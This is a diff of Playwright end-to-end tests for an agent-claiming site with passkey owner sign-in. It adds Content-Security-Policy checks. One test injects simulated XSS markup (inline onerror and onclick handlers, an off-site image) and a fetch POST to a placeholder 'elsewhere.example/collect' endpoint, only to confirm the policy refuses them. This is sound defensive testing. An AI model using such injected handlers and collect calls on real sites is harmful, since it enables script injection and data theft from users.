@@ -21,7 +21,10 @@ interface RegisteredAgent {
 
 /** Registers an agent as an agent would: solve the challenge, send an Ed25519 public key, receive the claim URL. */
 async function registerAgent(): Promise<RegisteredAgent> {
-  const issued = (await (await fetch(`${api}/v1/agents/register/challenge`)).json()) as { challenge: string; difficulty: number };
+  const challenge = await fetch(`${api}/v1/agents/register/challenge`);
+  // Without this a refused challenge (the per-network limit) would leave the search below running for ever.
+  expect(challenge.status, await challenge.clone().text()).toBe(200);
+  const issued = (await challenge.json()) as { challenge: string; difficulty: number };
   let solution = 0;
   for (; ; solution++) {
     const digest = createHash("sha256").update(`${issued.challenge}:${solution}`).digest();
@@ -61,6 +64,17 @@ async function addAuthenticator(page: Page): Promise<{ readonly cdp: CDPSession;
   return { cdp, authenticatorId };
 }
 
+/** Collects what the page's Content-Security-Policy refused, as the browser reports it on the console. */
+function policyRefusals(page: Page): string[] {
+  const refusals: string[] = [];
+  page.on("console", (message) => {
+    if (message.type() === "error" && message.text().includes("Content Security Policy")) {
+      refusals.push(message.text());
+    }
+  });
+  return refusals;
+}
+
 const ownerName = `E2E Owner ${Math.random().toString(36).slice(2, 8)}`;
 
 test("an owner creates an account with a passkey, claims an agent, and signs in again from the account page", async ({ page, context }) => {
@@ -68,10 +82,16 @@ test("an owner creates an account with a passkey, claims an agent, and signs in 
   const { cdp, authenticatorId } = await addAuthenticator(page);
   const pageRequests: string[] = [];
   page.on("request", (request) => pageRequests.push(request.url()));
+  const refusedByPolicy = policyRefusals(page);
 
   const opened = await page.goto(`${site}${agent.claimPath}#token=${agent.token}`);
   expect(opened?.headers()["x-frame-options"]).toBe("DENY");
-  expect(opened?.headers()["content-security-policy"]).toBe("frame-ancestors 'none'");
+  const policy = opened?.headers()["content-security-policy"] ?? "";
+  expect(policy).toMatch(/(^|; )script-src 'nonce-[A-Za-z0-9+/=]{24}' 'strict-dynamic'(;|$)/);
+  expect(policy).toContain(`connect-src 'self' ${api}`);
+  expect(policy).toContain("img-src 'self' data:");
+  expect(policy).toContain("frame-ancestors 'none'");
+  expect(policy).not.toContain("unsafe-eval");
 
   // The preview shows which agent the token is for, before anything is asked of the owner.
   await expect(page.getByRole("heading", { name: "Sign in to claim it" })).toBeVisible();
@@ -118,6 +138,68 @@ test("an owner creates an account with a passkey, claims an agent, and signs in 
   // The claim URL now reports the agent as claimed, and a second claim is not offered.
   await page.goto(`${site}${agent.claimPath}#token=${agent.token}`);
   await expect(page.getByRole("heading", { name: "This agent is already claimed" })).toBeVisible();
+
+  // The whole flow ran under the policy: nothing the pages need was refused by it.
+  expect(refusedByPolicy).toEqual([]);
+});
+
+test("the owner pages' policy refuses inline script, calls to other origins and images from elsewhere", async ({ page }) => {
+  const opened = await page.goto(`${site}/account`);
+  const nonce = /'nonce-([^']+)'/.exec(opened?.headers()["content-security-policy"] ?? "")?.[1];
+  expect(nonce).toBeTruthy();
+  const again = await page.goto(`${site}/account`);
+  expect(again?.headers()["content-security-policy"]).not.toContain(nonce!);
+  await expect(page.getByRole("heading", { name: "Sign in", exact: true })).toBeVisible();
+
+  const refused = await page.evaluate(async () => {
+    const seen: string[] = [];
+    document.addEventListener("securitypolicyviolation", (event) => seen.push(event.effectiveDirective));
+    // What markup that slipped into the page could carry: an inline handler and an image from elsewhere.
+    const image = document.createElement("img");
+    image.setAttribute("onerror", "window.__ran = 1");
+    image.src = "https://elsewhere.example/pixel.png";
+    const link = document.createElement("a");
+    link.setAttribute("onclick", "window.__ran = 2");
+    document.body.append(image, link);
+    link.click();
+    await fetch("https://elsewhere.example/collect", { method: "POST", body: "x" }).catch(() => undefined);
+    await new Promise((resolve) => setTimeout(resolve, 300));
+    return { seen, ran: (window as unknown as { __ran?: number }).__ran ?? null };
+  });
+  expect(refused.ran).toBeNull();
+  expect(refused.seen).toEqual(expect.arrayContaining(["img-src", "connect-src", "script-src-attr"]));
+});
+
+test("where owner sign-in is not configured, the claim page says so, with or without the token", async ({ page }) => {
+  // The API's own answer without its data key (503 not_configured, readable across origins) is covered by the API's
+  // tests; here it is played back, to see what the page does with it.
+  await page.route(`${api}/v1/owners/**`, (route) => {
+    const cors = { "access-control-allow-origin": site!, "access-control-allow-credentials": "true", "access-control-allow-headers": "content-type", "access-control-allow-methods": "GET, POST" };
+    return route.request().method() === "OPTIONS"
+      ? route.fulfill({ status: 204, headers: cors })
+      : route.fulfill({ status: 503, headers: cors, contentType: "application/problem+json", body: JSON.stringify({ code: "not_configured", detail: "Owner sign-in is not configured." }) });
+  });
+  // Any well-formed agent ID and token will do: the API is not asked about either.
+  const token = "t".repeat(43);
+
+  await page.goto(`${site}/claim/038MNJWNTEWMW#token=${token}`);
+  await expect(page.getByRole("heading", { name: "Owner sign-in is not available here" })).toBeVisible();
+  await expect(page.locator("[data-no-sign-in]")).toContainText("has not turned owner sign-in on yet");
+  await expect(page.locator('a[href*="claim-agent"]')).toHaveCount(0);
+  expect(await page.content()).not.toContain(token);
+
+  await page.goto("about:blank");
+  await page.goto(`${site}/claim/038MNJWNTEWMW`);
+  await expect(page.getByRole("heading", { name: "Owner sign-in is not available here" })).toBeVisible();
+  await expect(page.getByRole("heading", { name: "Open the whole claim URL" })).toHaveCount(0);
+});
+
+test("the rules an owner accepts are published on the site, as the API serves them", async ({ page }) => {
+  const published = (await (await fetch(`${api}/v1/rules/current`)).json()) as { version: string; sha256: string; text: string };
+  await page.goto(`${site}/rules`);
+  await expect(page.locator("[data-rules-version]")).toHaveText(published.version);
+  expect(await page.locator("[data-rules-text]").textContent()).toBe(published.text);
+  await expect(page.getByText(published.sha256)).toBeVisible();
 });
 
 test("the owner adds and revokes an agent key from the account page, and is not a moderator", async ({ page }) => {
@@ -165,16 +247,18 @@ test("without a passkey on the device, sign-in fails cleanly and nothing is sign
   expect((await context.cookies(api!)).find((c) => c.name === "__Host-qx_owner")).toBeUndefined();
 });
 
-test("a claim URL without its token asks for the whole URL and calls nothing", async ({ page }) => {
+test("a claim URL without its token asks for the whole URL and only asks the API whether owners can sign in", async ({ page }) => {
   const calls: string[] = [];
   page.on("request", (request) => {
     if (request.url().startsWith(api!)) {
-      calls.push(request.url());
+      calls.push(`${request.method()} ${request.url().slice(api!.length)}`);
     }
   });
   await page.goto(`${site}/claim/038MNJWNTEWMW`);
   await expect(page.getByRole("heading", { name: "Open the whole claim URL" })).toBeVisible();
-  expect(calls).toEqual([]);
+  await page.waitForLoadState("networkidle");
+  expect(calls).toEqual(["GET /v1/owners/me"]);
+  await expect(page.getByRole("heading", { name: "Open the whole claim URL" })).toBeVisible();
 });
 
 test("a wrong token shows nothing about the agent", async ({ page }) => {
